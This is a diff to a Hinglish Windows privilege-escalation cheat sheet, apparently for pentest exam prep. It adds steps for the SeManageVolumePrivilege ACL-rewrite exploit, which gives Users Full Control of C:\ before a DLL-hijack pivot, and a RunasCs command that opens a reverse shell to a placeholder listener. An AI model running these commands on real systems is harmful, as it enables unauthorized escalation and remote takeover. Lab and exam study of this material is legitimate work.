@@ -1804,7 +1804,7 @@ SeCreateSymbolicLinkPrivilege
 <tr><td><code>SeDebugPrivilege</code></td><td>Doosre processes open/debug karo — <code>whoami /priv | findstr SeDebug</code>, phir <code>tasklist /v</code> aur pehle ek non-LSASS process par process-handle test (13.7 / AD 9.6 LSASS gate dekho).</td></tr>
 <tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Kisi object ki ownership lo — apni banayi test file par validate karo, phir ACL change check karo <code>icacls</code>.</td></tr>
 <tr><td><code>SeLoadDriverPrivilege</code></td><td>Kernel driver load karo — signed driver chahiye. <code>sc create</code> ke liye admin chahiye, jo low-priv user ke paas nahi hota, isliye us tareeke se validate bilkul mat karo. Uske bajaye non-admin check: kya asal me koi vulnerable signed driver present hai? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — koi third-party/unsigned driver nahi = koi path nahi, privilege kuch bhi kahe.</td></tr>
-<tr><td><code>SeManageVolumePrivilege</code></td><td>Volume manage / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> aam users ke liye bhi succeed ho jaate hain, isliye ye kuch prove nahi karte. Koi reliable low-priv validation nahi — park kar do jab tak koi aur primitive na ho.</td></tr>
+<tr><td><code>SeManageVolumePrivilege</code></td><td>Volume security-descriptor rewrite — <code>whoami /priv</code> me privilege ka hona hi signal hai, Disabled ho tab bhi (program use enable kar sakta hai). Ye volume par <code>FSCTL_SD_GLOBAL_CHANGE</code> ko gate karta hai, jo security descriptors poore volume me dobara likh sakta hai (public tool <code>SeManageVolumeExploit</code> by CsEnox), e.g. <code>BUILTIN\Users</code> ko <code>C:\</code> par Full Control mil jana — prove karo <code>icacls C:\</code> / <code>icacls C:\Windows</code> before/after se, phir us writable location se aage badho jahan se SYSTEM process load karta hai (DLL replacement/hijack class, 13.10). <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> aam users ke liye bhi succeed ho jaate hain, isliye ye kuch prove nahi karte. Noisy hai aur ACLs poore volume me bigaad deta hai — pehle baseline <code>icacls</code> record karo, sirf exam/lab me (poora block neeche Sensitive Privilege Abuse me hai).</td></tr>
 <tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Symbolic links banao — validate karo <code>mklink</code> se ek test path par, phir check karo ki koi privileged process use follow karta hai ya nahi (link path kholne wale privileged process ke liye pspy/Procmon). Sirf link banana sirf privilege prove karta hai.</td></tr>
 </tbody></table>
 <span id="ref-13-20-sensitive-privilege-abuse"></span>
@@ -1863,6 +1863,24 @@ sekurlsa::logonpasswords
 #   3. Isi driver version ke matching exploit se driver ka vulnerable IOCTL
 #      trigger karo — is file me koi generic trigger record nahi hai.
 #   4. Cleanup: sc stop Capcom; sc delete Capcom; driver file hatao.
+
+# ── SeManageVolumePrivilege → volume ACL rewrite ──
+# Signal: whoami /priv me privilege listed hai, Disabled ho tab bhi — program
+# use enable kar sakta hai (EnableAllTokenPrivs class); tool khud enable karta hai.
+# Ye FSCTL_SD_GLOBAL_CHANGE ko gate karta hai: security descriptors poore
+# volume me dobara likhe jaate hain (SeManageVolumeExploit by CsEnox), e.g.
+# BUILTIN\Users ko C:\ par Full Control. Noisy/destructive — sirf exam/lab me.
+whoami /priv | findstr SeManageVolumePrivilege
+icacls C:\
+icacls C:\Windows
+# Woh baseline PEHLE record karo — ACL change aasani se undo nahi hota;
+# baseline aur change apni report/evidence me note karo.
+.\SeManageVolumeExploit.exe
+icacls C:\
+icacls C:\Windows
+# Proof: BUILTIN\Users ab (F) dikhata hai jahan baseline me nahi tha.
+# Phir pivot karo: woh writable location jahan se SYSTEM process load
+# karta hai — 13.10 wali DLL replacement/hijack class. fsutil/Get-Volume kuch prove nahi karte.
 </code></pre>
 </details>
 <details id="ref-13-6-dpapi-credential-stores">
@@ -1935,6 +1953,19 @@ cmdkey /list:DOMAIN   # per-target listing (akela cmdkey /list sirf current logo
 runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
 </code></pre>
 <p>Sirf tab use karo jab exact account aur permitted execution context pakka ho. Milne wali identity verify karo <code>whoami</code> aur <code>whoami /all</code> se; successful process launch se elevated privileges ka andaza mat lagao. Passwords command-line arguments me daalne ya privileged credentials bina zaroorat save karne se bacho.</p>
+<h3>Password pata hai, non-interactive shell hai — <code>RunasCs</code></h3>
+<p>Saada <code>runas</code> password interactively maangta hai; non-interactive shell me (reverse shell, WinRM, service context) woh prompt hang ho jata hai ya fail ho jata hai, isliye jo password tumhe pehle se pata hai woh daala hi nahi ja sakta. <code>RunasCs</code> iske badle password ko argument ke roop me leta hai aur usi shell se kaam karta hai. Pehle <code>whoami /all</code> se validate karo, nayi identity aur uski privileges prove karo, aur sirf tab shell lo — listener pehle. Ye is host par doosri identity ke roop me local execution hai; usi credential ko remote service par validate karna Evil-WinRM / impacket-wmiexec wala path hai, aur is tool ki one-line decision row AD / Windows Fallback Toolbox ki baaki decision rows ke saath hai.</p>
+<pre class="ref-code"><code class="language-cmd"># Pehle validate karo — harmless command, identity + privileges prove karo:
+.\RunasCs.exe $AUTH_USER "$AUTH_PASS" "cmd /c whoami /all" -d $DOMAIN
+# Us user ke roop me reverse shell — Kali listener PEHLE, phir:
+.\RunasCs.exe $AUTH_USER "$AUTH_PASS" cmd.exe -r $LHOST:$LPORT -d $DOMAIN
+# Local account: -d chhod do, ya domain value me hostname use karo.
+# Quoting trap: cmd.exe me single quotes literal hote hain — '$AUTH_PASS'
+# likhne se quotes password ka hissa ban jayenge. Double quotes use karo.
+# --bypass-uac local-admin ke UAC-filtered tokens ke liye hai; sirf
+# tab use karo jab whoami /all filtered token dikhaye, default me nahi.
+</code></pre>
+<p>Dhyaan do: password command line me rehta hai, process list me dikhta hai — sirf exam/lab me use karo, aur apne notes me use exposed record karo. <code>$AUTH_USER</code>, <code>$AUTH_PASS</code>, <code>$DOMAIN</code>, <code>$LHOST</code> aur <code>$LPORT</code> placeholders hain: Windows par asal values type karo, ye wahan expand nahi hote.</p>
 <h3>Credential escalation decision points</h3>
 <ul>
 <li>[ ] Kya credential store current user ke liye accessible hai?</li>
